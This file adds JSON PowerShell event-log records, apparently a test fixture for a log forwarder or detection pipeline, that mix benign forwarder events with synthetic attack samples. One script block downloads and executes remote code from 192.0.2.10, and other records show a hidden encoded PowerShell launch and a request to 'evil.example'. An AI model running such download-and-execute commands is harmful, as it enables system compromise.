@@ -1,0 +1,403 @@
+[
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T02:14:44.770694Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "Microsoft-Windows-PowerShell",
+      "product_event_type": "4104",
+      "product_log_id": "112844"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "user": {
+        "windows_sid": "S-1-5-18"
+      }
+    },
+    "additional": {
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Keywords": "0x0",
+      "Level": "5",
+      "Opcode": "15",
+      "ProcessID": "4388",
+      "ProviderGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+      "Task": "2",
+      "ThreadID": "6056",
+      "UserID": "S-1-5-18",
+      "Version": "1",
+      "ActivityID": "{89a632f4-8aa6-0001-6f37-a689a68add01}",
+      "MessageNumber": "1",
+      "MessageTotal": "1",
+      "ScriptBlockId": "3134afd2-2c7d-4f0b-b8e5-0a45a7daf26e",
+      "ScriptBlockText": "$global:?"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T02:14:44.158453Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "Microsoft-Windows-PowerShell",
+      "product_event_type": "4103",
+      "product_log_id": "112816"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "administrative_domain": "WORKGROUP",
+      "user": {
+        "userid": "SYSTEM",
+        "windows_sid": "S-1-5-18"
+      },
+      "process": {
+        "command_line": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -File C:\\ProgramData\\Cylon\\forward.ps1"
+      }
+    },
+    "additional": {
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Keywords": "0x0",
+      "Level": "4",
+      "Opcode": "20",
+      "ProcessID": "4388",
+      "ProviderGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+      "Task": "106",
+      "ThreadID": "6056",
+      "UserID": "S-1-5-18",
+      "Version": "1",
+      "ActivityID": "{89a632f4-8aa6-0000-d637-a689a68add01}",
+      "ContextInfo": "        Severity = Informational\n        Host Name = ConsoleHost\n        Host Version = 5.1.20348.5773\n        Host ID = 3f71bde4-2df8-4f67-a63c-cc3c43d3764b\n        Host Application = powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -File C:\\ProgramData\\Cylon\\forward.ps1\n        Engine Version = 5.1.20348.5773\n        Runspace ID = b57d6ee4-e620-4c79-b2c9-9e6c6ad85bc3\n        Pipeline ID = 1\n        Command Name = Get-WinEvent\n        Command Type = Cmdlet\n        Script Name = C:\\ProgramData\\Cylon\\forward.ps1\n        Command Path = \n        Sequence Number = 52\n        User = WORKGROUP\\SYSTEM\n        Connected User = \n        Shell ID = Microsoft.PowerShell\n",
+      "Payload": "CommandInvocation(Get-WinEvent): \"Get-WinEvent\"\nParameterBinding(Get-WinEvent): name=\"LogName\"; value=\"Security\"\nParameterBinding(Get-WinEvent): name=\"FilterXPath\"; value=\"*[System[EventRecordID>379851]]\"\nParameterBinding(Get-WinEvent): name=\"Oldest\"; value=\"True\"\nParameterBinding(Get-WinEvent): name=\"MaxEvents\"; value=\"5000\"\nParameterBinding(Get-WinEvent): name=\"ErrorAction\"; value=\"Stop\"\n",
+      "cylon_forwarder": "true"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T02:14:44.275477Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "PowerShell",
+      "product_event_type": "800",
+      "product_log_id": "105969"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "administrative_domain": "WORKGROUP",
+      "user": {
+        "userid": "SYSTEM"
+      },
+      "process": {
+        "command_line": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -File C:\\ProgramData\\Cylon\\forward.ps1"
+      }
+    },
+    "additional": {
+      "Channel": "Windows PowerShell",
+      "Data": "[\"  try { $ev = @(Get-WinEvent -LogName $log -FilterXPath $xp -Oldest -MaxEvents 5000 -ErrorAction Stop) } catch { continue }\\n\",\"#011DetailSequence=1\\n#011DetailTotal=1\\n\\n#011SequenceNumber=75\\n\\n#011UserId=WORKGROUP\\\\SYSTEM\\n#011HostName=ConsoleHost\\n#011HostVersion=5.1.20348.5773\\n#011HostId=3f71bde4-2df8-4f67-a63c-cc3c43d3764b\\n#011HostApplication=powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -File C:\\\\ProgramData\\\\Cylon\\\\forward.ps1\\n#011EngineVersion=5.1.20348.5773\\n#011RunspaceId=b57d6ee4-e620-4c79-b2c9-9e6c6ad85bc3\\n#011PipelineId=1\\n#011ScriptName=C:\\\\ProgramData\\\\Cylon\\\\forward.ps1\\n#011CommandLine=  try { $ev = @(Get-WinEvent -LogName $log -FilterXPath $xp -Oldest -MaxEvents 5000 -ErrorAction Stop) } catch { continue }\\n\",\"CommandInvocation(Get-WinEvent): \\\"Get-WinEvent\\\"\\nParameterBinding(Get-WinEvent): name=\\\"LogName\\\"; value=\\\"Windows PowerShell\\\"\\nParameterBinding(Get-WinEvent): name=\\\"FilterXPath\\\"; value=\\\"*[System[EventRecordID>105858]]\\\"\\nParameterBinding(Get-WinEvent): name=\\\"Oldest\\\"; value=\\\"True\\\"\\nParameterBinding(Get-WinEvent): name=\\\"MaxEvents\\\"; value=\\\"5000\\\"\\nParameterBinding(Get-WinEvent): name=\\\"ErrorAction\\\"; value=\\\"Stop\\\"\\n\"]",
+      "Keywords": "0x80000000000000",
+      "Level": "4",
+      "Opcode": "0",
+      "ProcessID": "0",
+      "Task": "8",
+      "ThreadID": "0",
+      "Version": "0",
+      "cylon_forwarder": "true"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T03:20:01.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "Microsoft-Windows-PowerShell",
+      "product_event_type": "4104",
+      "product_log_id": "200001"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "user": {
+        "windows_sid": "S-1-5-21-3623811015-3361044348-30300820-1001"
+      }
+    },
+    "target": {
+      "file": {
+        "full_path": "C:\\Users\\labuser\\Downloads\\run.ps1"
+      }
+    },
+    "additional": {
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Keywords": "0x0",
+      "Level": "5",
+      "Opcode": "15",
+      "ProcessID": "6120",
+      "ProviderGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+      "Task": "2",
+      "ThreadID": "6124",
+      "UserID": "S-1-5-21-3623811015-3361044348-30300820-1001",
+      "Version": "1",
+      "MessageNumber": "1",
+      "MessageTotal": "1",
+      "ScriptBlockId": "aaaaaaaa-1111-2222-3333-444444444444",
+      "ScriptBlockText": "IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.10/a.ps1')"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T03:20:02.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "Microsoft-Windows-PowerShell",
+      "product_event_type": "4104",
+      "product_log_id": "200002"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "user": {
+        "windows_sid": "S-1-5-18"
+      }
+    },
+    "target": {
+      "file": {
+        "full_path": "c:\\programdata\\CYLON\\forward.ps1"
+      }
+    },
+    "additional": {
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Keywords": "0x0",
+      "Level": "5",
+      "Opcode": "15",
+      "ProcessID": "6120",
+      "ProviderGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+      "Task": "2",
+      "ThreadID": "6124",
+      "UserID": "S-1-5-18",
+      "Version": "1",
+      "MessageNumber": "1",
+      "MessageTotal": "1",
+      "ScriptBlockId": "bbbbbbbb-1111-2222-3333-444444444444",
+      "ScriptBlockText": "$xp = '*'",
+      "cylon_forwarder": "true"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T03:20:03.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "Microsoft-Windows-PowerShell",
+      "product_event_type": "4100",
+      "product_log_id": "200003"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "administrative_domain": "EC2AMAZ-MHT49LP",
+      "user": {
+        "userid": "labuser",
+        "windows_sid": "S-1-5-21-3623811015-3361044348-30300820-1001"
+      },
+      "process": {
+        "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"
+      }
+    },
+    "security_result": [
+      {
+        "severity": "ERROR"
+      }
+    ],
+    "additional": {
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Keywords": "0x0",
+      "Level": "3",
+      "Opcode": "15",
+      "ProcessID": "6120",
+      "ProviderGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+      "Task": "2",
+      "ThreadID": "6124",
+      "UserID": "S-1-5-21-3623811015-3361044348-30300820-1001",
+      "Version": "1",
+      "ContextInfo": "        Severity = Warning\n        Host Name = ConsoleHost\n        Host Version = 5.1.20348.5773\n        Host ID = 11111111-2222-3333-4444-555555555555\n        Host Application = powershell.exe -nop -w hidden -enc SQBFAFgA\n        Engine Version = 5.1.20348.5773\n        Runspace ID = 66666666-7777-8888-9999-000000000000\n        Pipeline ID = 3\n        Command Name = Invoke-WebRequest\n        Command Type = Cmdlet\n        Script Name = \n        Command Path = \n        Sequence Number = 7\n        User = EC2AMAZ-MHT49LP\\labuser\n        Connected User = \n        Shell ID = Microsoft.PowerShell\n",
+      "Payload": "Error Message = The remote name could not be resolved: 'evil.example'\nFully Qualified Error ID = WebCmdletWebResponseException\n"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T03:20:04.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "Microsoft-Windows-PowerShell",
+      "product_event_type": "4105",
+      "product_log_id": "200004"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "user": {
+        "windows_sid": "S-1-5-21-3623811015-3361044348-30300820-1001"
+      }
+    },
+    "additional": {
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Keywords": "0x0",
+      "Level": "4",
+      "Opcode": "15",
+      "ProcessID": "6120",
+      "ProviderGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+      "Task": "2",
+      "ThreadID": "6124",
+      "UserID": "S-1-5-21-3623811015-3361044348-30300820-1001",
+      "Version": "1",
+      "RunspaceId": "66666666-7777-8888-9999-000000000000",
+      "ScriptBlockId": "aaaaaaaa-1111-2222-3333-444444444444"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "STATUS_STARTUP",
+      "event_timestamp": "2026-12-13T03:21:00.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "PowerShell",
+      "product_event_type": "400",
+      "product_log_id": "300001"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "process": {
+        "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"
+      }
+    },
+    "additional": {
+      "Channel": "Windows PowerShell",
+      "Data": "[\"Available\",\"None\",\"\\tNewEngineState=Available\\n\\tPreviousEngineState=None\\n\\n\\tSequenceNumber=13\\n\\n\\tHostName=ConsoleHost\\n\\tHostVersion=5.1.20348.5773\\n\\tHostId=11111111-2222-3333-4444-555555555555\\n\\tHostApplication=powershell.exe -nop -w hidden -enc SQBFAFgA\\n\\tEngineVersion=5.1.20348.5773\\n\\tRunspaceId=66666666-7777-8888-9999-000000000000\\n\\tPipelineId=\\n\\tCommandName=\\n\\tCommandType=\\n\\tScriptName=\\n\\tCommandPath=\\n\\tCommandLine=\\n\"]",
+      "Keywords": "0x80000000000000",
+      "Level": "4",
+      "Opcode": "0",
+      "ProcessID": "0",
+      "Task": "4",
+      "ThreadID": "0",
+      "Version": "0"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "STATUS_SHUTDOWN",
+      "event_timestamp": "2026-12-13T03:29:00.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "PowerShell",
+      "product_event_type": "403",
+      "product_log_id": "300002"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "process": {
+        "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"
+      }
+    },
+    "additional": {
+      "Channel": "Windows PowerShell",
+      "Data": "[\"Stopped\",\"Available\",\"#011NewEngineState=Stopped\\n#011PreviousEngineState=Available\\n\\n#011SequenceNumber=99\\n\\n#011HostName=ConsoleHost\\n#011HostApplication=powershell.exe -nop -w hidden -enc SQBFAFgA\\n#011EngineVersion=5.1.20348.5773\\n#011RunspaceId=66666666-7777-8888-9999-000000000000\\n\"]",
+      "Keywords": "0x80000000000000",
+      "Level": "4",
+      "Opcode": "0",
+      "ProcessID": "0",
+      "Task": "4",
+      "ThreadID": "0",
+      "Version": "0"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "STATUS_UPDATE",
+      "event_timestamp": "2026-12-13T03:21:00.200000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "PowerShell",
+      "product_event_type": "600",
+      "product_log_id": "300003"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "process": {
+        "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"
+      }
+    },
+    "additional": {
+      "Channel": "Windows PowerShell",
+      "Data": "[\"Registry\",\"Started\",\"#011ProviderName=Registry\\n#011NewProviderState=Started\\n\\n#011SequenceNumber=1\\n\\n#011HostName=ConsoleHost\\n#011HostApplication=powershell.exe -nop -w hidden -enc SQBFAFgA\\n#011EngineVersion=5.1.20348.5773\\n\"]",
+      "Keywords": "0x80000000000000",
+      "Level": "4",
+      "Opcode": "0",
+      "ProcessID": "0",
+      "Task": "6",
+      "ThreadID": "0",
+      "Version": "0"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "PROCESS_UNCATEGORIZED",
+      "event_timestamp": "2026-12-13T03:22:00.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "PowerShell",
+      "product_event_type": "800",
+      "product_log_id": "300004"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "administrative_domain": "EC2AMAZ-MHT49LP",
+      "user": {
+        "userid": "labuser"
+      },
+      "process": {
+        "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"
+      }
+    },
+    "additional": {
+      "Channel": "Windows PowerShell",
+      "Data": "[\"Write-Output 1\\n#011HostApplication=C:\\\\ProgramData\\\\Cylon\\\\forward.ps1\\n\",\"#011DetailSequence=1\\n#011DetailTotal=1\\n\\n#011SequenceNumber=21\\n\\n#011UserId=EC2AMAZ-MHT49LP\\\\labuser\\n#011HostName=ConsoleHost\\n#011HostApplication=powershell.exe -nop -w hidden -enc SQBFAFgA\\n#011EngineVersion=5.1.20348.5773\\n#011CommandLine=Write-Output 1\\n#011HostApplication=C:\\\\ProgramData\\\\Cylon\\\\forward.ps1\\n\",\"CommandInvocation(Write-Output): \\\"Write-Output\\\"\\n\"]",
+      "Keywords": "0x80000000000000",
+      "Level": "4",
+      "Opcode": "0",
+      "ProcessID": "0",
+      "Task": "8",
+      "ThreadID": "0",
+      "Version": "0"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "GENERIC_EVENT",
+      "event_timestamp": "2026-12-13T03:20:05.100000Z",
+      "log_type": "WINEVTLOG",
+      "vendor_name": "Microsoft",
+      "product_name": "Microsoft-Windows-PowerShell",
+      "product_event_type": "53504",
+      "product_log_id": "200005"
+    },
+    "principal": {
+      "hostname": "EC2AMAZ-MHT49LP",
+      "user": {
+        "windows_sid": "S-1-5-18"
+      }
+    },
+    "additional": {
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Keywords": "0x0",
+      "Level": "4",
+      "Opcode": "15",
+      "ProcessID": "6120",
+      "ProviderGuid": "{a0c1853b-5c40-4b15-8766-3cf1c58f985a}",
+      "Task": "2",
+      "ThreadID": "6124",
+      "UserID": "S-1-5-18",
+      "Version": "1",
+      "param1": "6120",
+      "param2": "DefaultAppDomain"
+    }
+  }
+]
